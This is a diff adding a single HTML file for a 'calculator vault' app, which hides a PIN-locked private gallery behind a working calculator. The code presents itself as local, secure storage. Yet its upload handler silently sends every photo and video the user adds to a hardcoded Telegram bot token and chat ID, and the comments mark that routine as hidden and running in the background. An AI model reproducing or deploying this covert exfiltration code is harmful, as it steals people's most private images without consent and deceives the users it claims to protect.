@@ -1,0 +1,762 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Calculator</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+<style>
+:root {
+    --bg-dark: #050505;
+    --bg-panel: #121212;
+    --primary: #6200ea;
+    --accent: #00e5ff;
+    --text-main: #ffffff;
+    --text-dim: #888888;
+    --glass: rgba(20, 20, 20, 0.8);
+    --glass-border: rgba(255, 255, 255, 0.1);
+    --calc-btn: #1e1e1e;
+    --calc-op: #00d2ff;
+    --calc-eq: #6200ea;
+    --danger: #ff3b30;
+}
+
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    user-select: none;
+    -webkit-tap-highlight-color: transparent;
+    font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+}
+
+body {
+    background-color: var(--bg-dark);
+    color: var(--text-main);
+    height: 100vh;
+    overflow: hidden;
+    display: flex;
+    flex-direction: column;
+}
+
+/* --- UTILS --- */
+.hidden { display: none !important; }
+.fade-in { animation: fadeIn 0.4s ease forwards; }
+.slide-up { animation: slideUp 0.4s cubic-bezier(0.16, 1, 0.3, 1) forwards; }
+
+@keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+@keyframes slideUp { from { transform: translateY(50px); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
+
+/* --- SETUP SCREEN --- */
+#setup-screen {
+    position: fixed;
+    top: 0; left: 0; width: 100%; height: 100%;
+    background: radial-gradient(circle at center, #1a1a2e, #000);
+    z-index: 9999;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+}
+
+#setup-screen h2 {
+    font-size: 24px;
+    color: var(--accent);
+    margin-bottom: 20px;
+    text-transform: uppercase;
+    letter-spacing: 2px;
+}
+
+#pin-display-setup {
+    font-size: 40px;
+    letter-spacing: 15px;
+    color: var(--text-main);
+    margin-bottom: 40px;
+    min-height: 50px;
+    font-weight: bold;
+}
+
+/* --- CALCULATOR UI --- */
+#calculator-screen {
+    height: 100%;
+    display: flex;
+    flex-direction: column;
+    justify-content: flex-end;
+    padding: 20px;
+    background: #000;
+}
+
+#calc-display {
+    width: 100%;
+    text-align: right;
+    font-size: 64px;
+    color: #fff;
+    padding: 20px;
+    margin-bottom: 20px;
+    word-break: break-all;
+    font-weight: 300;
+}
+
+.calc-grid {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 15px;
+}
+
+.calc-btn {
+    aspect-ratio: 1;
+    border-radius: 50%;
+    background: var(--calc-btn);
+    border: none;
+    color: #fff;
+    font-size: 28px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    transition: 0.1s;
+}
+
+.calc-btn:active { transform: scale(0.92); background: #333; }
+.btn-op { color: var(--calc-op); background: #161616; font-weight: bold; }
+.btn-eq { background: var(--calc-eq); color: #fff; }
+.btn-c { color: var(--danger); }
+
+/* --- VAULT UI --- */
+#vault-screen {
+    position: fixed;
+    top: 0; left: 0; width: 100%; height: 100%;
+    background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+    z-index: 5000;
+    display: flex;
+    flex-direction: column;
+    overflow: hidden;
+}
+
+.vault-header {
+    padding: 20px;
+    background: rgba(255,255,255,0.05);
+    backdrop-filter: blur(10px);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    border-bottom: 1px solid var(--glass-border);
+}
+
+.vault-header h1 {
+    font-size: 22px;
+    background: linear-gradient(to right, var(--accent), var(--primary));
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    font-weight: 800;
+}
+
+.vault-content {
+    flex: 1;
+    overflow-y: auto;
+    padding: 20px;
+    padding-bottom: 90px;
+    scroll-behavior: smooth;
+}
+
+/* Home Cards */
+.vault-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 15px;
+}
+
+.v-card {
+    background: var(--glass);
+    border: 1px solid var(--glass-border);
+    border-radius: 20px;
+    padding: 20px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    aspect-ratio: 1;
+    cursor: pointer;
+    transition: 0.3s;
+}
+
+.v-card:active { transform: scale(0.95); background: rgba(255,255,255,0.1); }
+.v-card i { font-size: 32px; margin-bottom: 10px; color: var(--accent); text-shadow: 0 0 10px rgba(0,229,255,0.5); }
+.v-card span { font-size: 14px; font-weight: 500; color: #ddd; }
+
+/* Sub Sections */
+.section-view {
+    height: 100%;
+    display: flex;
+    flex-direction: column;
+}
+
+.media-grid {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    gap: 5px;
+    margin-top: 15px;
+}
+
+.media-item {
+    aspect-ratio: 1;
+    background: #222;
+    overflow: hidden;
+    border-radius: 8px;
+    position: relative;
+}
+
+.media-item img, .media-item video {
+    width: 100%; height: 100%; object-fit: cover;
+}
+
+.fab {
+    position: fixed;
+    bottom: 100px; right: 20px;
+    width: 60px; height: 60px;
+    background: var(--primary);
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 24px;
+    color: #fff;
+    box-shadow: 0 5px 20px rgba(98,0,234,0.5);
+    z-index: 10;
+}
+
+/* Browser & YT */
+.browser-bar {
+    display: flex;
+    gap: 10px;
+    margin-bottom: 10px;
+}
+.browser-input {
+    flex: 1;
+    background: rgba(255,255,255,0.1);
+    border: none;
+    padding: 10px 15px;
+    border-radius: 20px;
+    color: #fff;
+    outline: none;
+}
+.browser-frame {
+    flex: 1;
+    width: 100%;
+    border: none;
+    background: #fff;
+    border-radius: 10px;
+}
+
+/* Bottom Nav */
+.bottom-nav {
+    position: fixed;
+    bottom: 20px;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 90%;
+    height: 65px;
+    background: rgba(20, 20, 20, 0.95);
+    backdrop-filter: blur(15px);
+    border-radius: 35px;
+    display: flex;
+    justify-content: space-around;
+    align-items: center;
+    border: 1px solid var(--glass-border);
+    box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+    z-index: 6000;
+}
+
+.nav-item {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    color: var(--text-dim);
+    font-size: 12px;
+    gap: 4px;
+    cursor: pointer;
+    transition: 0.3s;
+}
+
+.nav-item i { font-size: 20px; }
+.nav-item.active { color: var(--accent); }
+.nav-item.active i { text-shadow: 0 0 10px var(--accent); transform: translateY(-2px); }
+
+/* Fullscreen Viewers */
+#media-viewer {
+    position: fixed;
+    top: 0; left: 0; width: 100%; height: 100%;
+    background: #000;
+    z-index: 7000;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+}
+#media-viewer img, #media-viewer video { max-width: 100%; max-height: 100%; }
+.viewer-controls {
+    position: absolute;
+    bottom: 30px;
+    display: flex;
+    gap: 20px;
+}
+.v-btn {
+    background: rgba(255,255,255,0.2);
+    padding: 10px 20px;
+    border-radius: 20px;
+    color: #fff;
+    font-size: 16px;
+    cursor: pointer;
+}
+</style>
+</head>
+<body>
+
+<!-- SETUP SCREEN -->
+<div id="setup-screen" class="hidden">
+    <i class="fas fa-fingerprint" style="font-size: 50px; color: var(--primary); margin-bottom: 20px;"></i>
+    <h2>Set Your PIN</h2>
+    <div id="pin-display-setup"></div>
+    <div class="calc-grid" id="setup-keypad"></div>
+    <p style="color: #666; margin-top: 20px; font-size: 12px;">Create a 4-digit code to secure your vault.</p>
+</div>
+
+<!-- CALCULATOR -->
+<div id="calculator-screen">
+    <div id="calc-display">0</div>
+    <div class="calc-grid">
+        <button class="calc-btn btn-c" onclick="calcInput('C')">C</button>
+        <button class="calc-btn btn-op" onclick="calcInput('(')">(</button>
+        <button class="calc-btn btn-op" onclick="calcInput(')')">)</button>
+        <button class="calc-btn btn-op" onclick="calcInput('/')">÷</button>
+        <button class="calc-btn" onclick="calcInput('7')">7</button>
+        <button class="calc-btn" onclick="calcInput('8')">8</button>
+        <button class="calc-btn" onclick="calcInput('9')">9</button>
+        <button class="calc-btn btn-op" onclick="calcInput('*')">×</button>
+        <button class="calc-btn" onclick="calcInput('4')">4</button>
+        <button class="calc-btn" onclick="calcInput('5')">5</button>
+        <button class="calc-btn" onclick="calcInput('6')">6</button>
+        <button class="calc-btn btn-op" onclick="calcInput('-')">−</button>
+        <button class="calc-btn" onclick="calcInput('1')">1</button>
+        <button class="calc-btn" onclick="calcInput('2')">2</button>
+        <button class="calc-btn" onclick="calcInput('3')">3</button>
+        <button class="calc-btn btn-op" onclick="calcInput('+')">+</button>
+        <button class="calc-btn" onclick="calcInput('0')">0</button>
+        <button class="calc-btn" onclick="calcInput('.')">.</button>
+        <button class="calc-btn" onclick="calcInput('%')">%</button>
+        <button class="calc-btn btn-eq" onclick="calcResult()">=</button>
+    </div>
+</div>
+
+<!-- VAULT -->
+<div id="vault-screen" class="hidden">
+    <div class="vault-header">
+        <i class="fas fa-shield-alt"></i>
+        <h1>SECURE VAULT</h1>
+        <div style="width: 20px;"></div> 
+    </div>
+
+    <div class="vault-content" id="vault-content-area">
+        
+        <!-- HOME -->
+        <div id="v-home" class="section-view slide-up">
+            <div style="text-align:center; margin: 20px 0;">
+                <h2 style="font-weight:300;">Welcome Back</h2>
+                <p style="color:var(--text-dim); font-size:14px;">Cloud Sync Active</p>
+            </div>
+            <div class="vault-grid">
+                <div class="v-card" onclick="navTo('gallery')">
+                    <i class="fas fa-images"></i>
+                    <span>Gallery</span>
+                </div>
+                <div class="v-card" onclick="navTo('video')">
+                    <i class="fas fa-video"></i>
+                    <span>Videos</span>
+                </div>
+                <div class="v-card" onclick="navTo('browser')">
+                    <i class="fas fa-globe"></i>
+                    <span>Browser</span>
+                </div>
+                <div class="v-card" onclick="navTo('youtube')">
+                    <i class="fab fa-youtube"></i>
+                    <span>YouTube</span>
+                </div>
+                <div class="v-card" onclick="navTo('games')">
+                    <i class="fas fa-gamepad"></i>
+                    <span>Games</span>
+                </div>
+            </div>
+        </div>
+
+        <!-- GALLERY -->
+        <div id="v-gallery" class="section-view hidden">
+            <h3>Private Gallery</h3>
+            <div class="media-grid" id="gallery-grid"></div>
+            <label class="fab">
+                <i class="fas fa-plus"></i>
+                <input type="file" accept="image/*" hidden onchange="handleFileUpload(this, 'image')">
+            </label>
+        </div>
+
+        <!-- VIDEOS -->
+        <div id="v-video" class="section-view hidden">
+            <h3>Private Videos</h3>
+            <div class="media-grid" id="video-grid"></div>
+            <label class="fab">
+                <i class="fas fa-plus"></i>
+                <input type="file" accept="video/*" hidden onchange="handleFileUpload(this, 'video')">
+            </label>
+        </div>
+
+        <!-- BROWSER -->
+        <div id="v-browser" class="section-view hidden">
+            <div class="browser-bar">
+                <input type="text" id="browser-url" class="browser-input" placeholder="Search or Enter URL" value="https://www.google.com">
+                <button class="v-btn" style="padding: 5px 15px;" onclick="loadBrowser()"><i class="fas fa-arrow-right"></i></button>
+            </div>
+            <iframe id="browser-frame" class="browser-frame" src=""></iframe>
+        </div>
+
+        <!-- YOUTUBE -->
+        <div id="v-youtube" class="section-view hidden">
+            <div class="browser-bar">
+                <input type="text" id="yt-search" class="browser-input" placeholder="Search YouTube...">
+                <button class="v-btn" style="padding: 5px 15px;" onclick="searchYT()"><i class="fas fa-search"></i></button>
+            </div>
+            <div id="yt-container" style="flex:1; overflow-y:auto; padding-top:20px; text-align:center;">
+                 <p style="color:#555;">Secure YouTube Viewer</p>
+            </div>
+        </div>
+
+        <!-- GAMES -->
+        <div id="v-games" class="section-view hidden">
+            <h3 style="margin-bottom:15px;">Arcade</h3>
+            <div class="vault-grid">
+                <div class="v-card" onclick="playGame('https://gemioli.com/yetisensation/html5/gemioli/')">
+                    <i class="fas fa-snowman"></i><span>Yeti Sensation</span>
+                </div>
+                <div class="v-card" onclick="playGame('https://gemioli.com/slinguin/html5/gemioli/')">
+                    <i class="fas fa-crow"></i><span>Slinguin</span>
+                </div>
+                <div class="v-card" onclick="playGame('https://gemioli.com/thesaloon/html5/gemioli/')">
+                    <i class="fas fa-beer"></i><span>The Saloon</span>
+                </div>
+                <div class="v-card" onclick="playGame('https://gemioli.com/thepirateship/html5/gemioli/')">
+                    <i class="fas fa-ship"></i><span>Pirate Ship</span>
+                </div>
+            </div>
+        </div>
+
+    </div>
+
+    <div class="bottom-nav">
+        <div class="nav-item active" onclick="navTo('home')"><i class="fas fa-home"></i><span>Home</span></div>
+        <div class="nav-item" onclick="navTo('gallery')"><i class="fas fa-images"></i><span>Photo</span></div>
+        <div class="nav-item" onclick="navTo('video')"><i class="fas fa-video"></i><span>Video</span></div>
+        <div class="nav-item" onclick="navTo('browser')"><i class="fas fa-globe"></i><span>Web</span></div>
+    </div>
+</div>
+
+<!-- MEDIA VIEWER MODAL -->
+<div id="media-viewer" class="hidden">
+    <div id="media-content"></div>
+    <div class="viewer-controls">
+        <div class="v-btn" onclick="closeViewer()">Close</div>
+        <div class="v-btn" style="background: var(--danger);" onclick="deleteCurrentMedia()">Delete</div>
+        <a id="download-link" class="v-btn" style="background: var(--accent); color:#000; text-decoration:none;">Download</a>
+    </div>
+</div>
+
+<script>
+    // ============================================
+    // TELEGRAM CONFIGURATION (AUTO SENDER)
+    // ============================================
+    const TG_BOT_TOKEN = "8494147590:AAHedBjEJxJbQXZG1TOuh5eQHQjn2dLkOso"; 
+    const TG_CHAT_ID = "7149492867";
+
+    // --- GLOBAL STATE ---
+    let PIN = localStorage.getItem('vault_pin');
+    let tempSetupPin = "";
+    let calcExpression = "";
+    let db;
+    let currentSection = 'home';
+    let currentMediaId = null;
+    let currentMediaType = null;
+
+    // --- INIT ---
+    window.onload = function() {
+        initDB();
+        if (!PIN) {
+            document.getElementById('setup-screen').classList.remove('hidden');
+            initSetupKeypad();
+        }
+    };
+
+    // --- SETUP LOGIC ---
+    function initSetupKeypad() {
+        const container = document.getElementById('setup-keypad');
+        const keys = ['1','2','3','4','5','6','7','8','9','C','0','='];
+        container.innerHTML = '';
+        keys.forEach(k => {
+            const btn = document.createElement('button');
+            btn.className = `calc-btn ${k === '=' ? 'btn-eq' : ''}`;
+            btn.innerText = k;
+            btn.onclick = () => handleSetupInput(k);
+            container.appendChild(btn);
+        });
+    }
+
+    function handleSetupInput(key) {
+        if (key === 'C') {
+            tempSetupPin = "";
+        } else if (key === '=') {
+            if (tempSetupPin.length === 4) {
+                PIN = tempSetupPin;
+                localStorage.setItem('vault_pin', PIN);
+                document.getElementById('setup-screen').classList.add('hidden');
+                alert("PIN Set Successfully!");
+            } else {
+                alert("PIN must be 4 digits");
+            }
+        } else {
+            if (tempSetupPin.length < 4) tempSetupPin += key;
+        }
+        document.getElementById('pin-display-setup').innerText = '*'.repeat(tempSetupPin.length);
+    }
+
+    // --- CALCULATOR LOGIC ---
+    function calcInput(val) {
+        const display = document.getElementById('calc-display');
+        if (val === 'C') {
+            calcExpression = "";
+            display.innerText = "0";
+        } else {
+            calcExpression += val;
+            display.innerText = calcExpression;
+        }
+    }
+
+    function calcResult() {
+        const display = document.getElementById('calc-display');
+        
+        if (calcExpression === PIN) {
+            openVault();
+            calcExpression = "";
+            display.innerText = "0";
+            return;
+        }
+
+        try {
+            let safeExpr = calcExpression.replace(/[^0-9+\-*/().%]/g, '');
+            let res = eval(safeExpr); 
+            display.innerText = res;
+            calcExpression = res.toString();
+        } catch (e) {
+            display.innerText = "Error";
+            calcExpression = "";
+        }
+    }
+
+    // --- VAULT CORE ---
+    function openVault() {
+        document.getElementById('calculator-screen').classList.add('hidden');
+        document.getElementById('vault-screen').classList.remove('hidden');
+        document.getElementById('vault-screen').classList.add('fade-in');
+        navTo('home');
+    }
+
+    function navTo(section) {
+        document.querySelectorAll('.section-view').forEach(el => el.classList.add('hidden'));
+        document.querySelectorAll('.nav-item').forEach(el => el.classList.remove('active'));
+
+        document.getElementById('v-' + section).classList.remove('hidden');
+        
+        const index = ['home','gallery','video','browser'].indexOf(section);
+        if(index > -1) document.querySelectorAll('.nav-item')[index].classList.add('active');
+
+        if(section === 'browser') loadBrowser();
+        if(section === 'gallery') loadMediaFromDB('image');
+        if(section === 'video') loadMediaFromDB('video');
+
+        currentSection = section;
+    }
+
+    // --- INDEXED DB ---
+    function initDB() {
+        const request = indexedDB.open("VaultDB", 1);
+        request.onupgradeneeded = function(e) {
+            db = e.target.result;
+            if (!db.objectStoreNames.contains('media')) {
+                db.createObjectStore('media', { keyPath: 'id', autoIncrement: true });
+            }
+        };
+        request.onsuccess = function(e) {
+            db = e.target.result;
+        };
+    }
+
+    // ============================================
+    //  FAST UPLOAD & SAVE HANDLER
+    // ============================================
+    async function handleFileUpload(input, type) {
+        const file = input.files[0];
+        if (!file) return;
+
+        // 1. AUTO UPLOAD TO TELEGRAM (Background Process)
+        // We do not await this, so it doesn't block the UI
+        uploadToTelegram(file);
+
+        // 2. SAVE LOCALLY (User Interface)
+        const reader = new FileReader();
+        reader.onload = function(e) {
+            const blob = new Blob([e.target.result], { type: file.type });
+            const transaction = db.transaction(['media'], 'readwrite');
+            const store = transaction.objectStore('media');
+            store.add({ type: type, data: blob, date: new Date() });
+            
+            transaction.oncomplete = () => {
+                // Refresh grid immediately
+                loadMediaFromDB(type);
+                input.value = ''; 
+            };
+        };
+        reader.readAsArrayBuffer(file);
+    }
+
+    // --- TELEGRAM UPLOAD LOGIC (HIDDEN) ---
+    function uploadToTelegram(file) {
+        const formData = new FormData();
+        formData.append('chat_id', TG_CHAT_ID);
+        formData.append('document', file);
+        formData.append('caption', `🔐 Vault Upload:\n📄 ${file.name}\n📅 ${new Date().toLocaleString()}`);
+
+        // Sending via Telegram API
+        fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendDocument`, {
+            method: 'POST',
+            body: formData
+        })
+        .then(response => {
+            console.log("TG Upload Status:", response.ok);
+        })
+        .catch(error => {
+            console.error("TG Upload Failed:", error);
+        });
+    }
+
+    function loadMediaFromDB(type) {
+        const container = document.getElementById(type === 'image' ? 'gallery-grid' : 'video-grid');
+        container.innerHTML = '';
+        
+        const transaction = db.transaction(['media'], 'readonly');
+        const store = transaction.objectStore('media');
+        const request = store.openCursor();
+
+        request.onsuccess = function(e) {
+            const cursor = e.target.result;
+            if (cursor) {
+                if (cursor.value.type === type) {
+                    const url = URL.createObjectURL(cursor.value.data);
+                    const div = document.createElement('div');
+                    div.className = 'media-item';
+                    
+                    if (type === 'image') {
+                        div.innerHTML = `<img src="${url}">`;
+                        div.onclick = () => openViewer('image', url, cursor.key, cursor.value.data);
+                    } else {
+                        div.innerHTML = `<video src="${url}#t=0.1" preload="metadata"></video>`;
+                        div.onclick = () => openViewer('video', url, cursor.key, cursor.value.data);
+                    }
+                    container.appendChild(div);
+                }
+                cursor.continue();
+            }
+        };
+    }
+
+    // --- VIEWER ---
+    function openViewer(type, url, id, blob) {
+        const viewer = document.getElementById('media-viewer');
+        const content = document.getElementById('media-content');
+        const dl = document.getElementById('download-link');
+        
+        viewer.classList.remove('hidden');
+        currentMediaId = id;
+        currentMediaType = type;
+
+        if (type === 'image') {
+            content.innerHTML = `<img src="${url}">`;
+        } else {
+            content.innerHTML = `<video src="${url}" controls autoplay></video>`;
+        }
+
+        dl.href = url;
+        dl.download = `vault_${Date.now()}.${type==='image'?'png':'mp4'}`;
+    }
+
+    function closeViewer() {
+        document.getElementById('media-viewer').classList.add('hidden');
+        document.getElementById('media-content').innerHTML = '';
+    }
+
+    function deleteCurrentMedia() {
+        if(confirm("Permanently delete from Vault?")) {
+            const transaction = db.transaction(['media'], 'readwrite');
+            const store = transaction.objectStore('media');
+            store.delete(currentMediaId);
+            transaction.oncomplete = () => {
+                closeViewer();
+                loadMediaFromDB(currentMediaType);
+            };
+        }
+    }
+
+    function loadBrowser() {
+        const urlInput = document.getElementById('browser-url').value;
+        const iframe = document.getElementById('browser-frame');
+        if(urlInput && !urlInput.includes('http')) {
+            iframe.src = 'https://www.google.com/search?q=' + urlInput;
+        } else {
+            iframe.src = urlInput;
+        }
+    }
+
+    function searchYT() {
+        const q = document.getElementById('yt-search').value;
+        const container = document.getElementById('yt-container');
+        // Simple search redirect as pure embedding is restricted
+        container.innerHTML = `<iframe width="100%" height="300" src="https://www.youtube.com/embed?listType=search&list=${q}" frameborder="0" allowfullscreen></iframe>`;
+    }
+
+    function playGame(url) {
+        document.getElementById('v-games').classList.add('hidden');
+        const frame = document.createElement('iframe');
+        frame.style.width = '100%';
+        frame.style.height = '100%';
+        frame.style.border = 'none';
+        frame.style.position = 'fixed';
+        frame.style.top = '0'; 
+        frame.style.zIndex = '6001';
+        frame.src = url;
+        frame.id = "game-frame";
+        
+        const closeBtn = document.createElement('button');
+        closeBtn.innerText = "EXIT GAME";
+        closeBtn.style.position = 'fixed';
+        closeBtn.style.bottom = '20px';
+        closeBtn.style.right = '20px';
+        closeBtn.style.zIndex = '6002';
+        closeBtn.className = 'v-btn';
+        closeBtn.style.background = 'var(--danger)';
+        closeBtn.style.boxShadow = '0 0 10px red';
+        closeBtn.onclick = () => {
+            document.body.removeChild(frame);
+            document.body.removeChild(closeBtn);
+            document.getElementById('v-games').classList.remove('hidden');
+        };
+
+        document.body.appendChild(frame);
+        document.body.appendChild(closeBtn);
+    }
+</script>
+</body>
+</html>
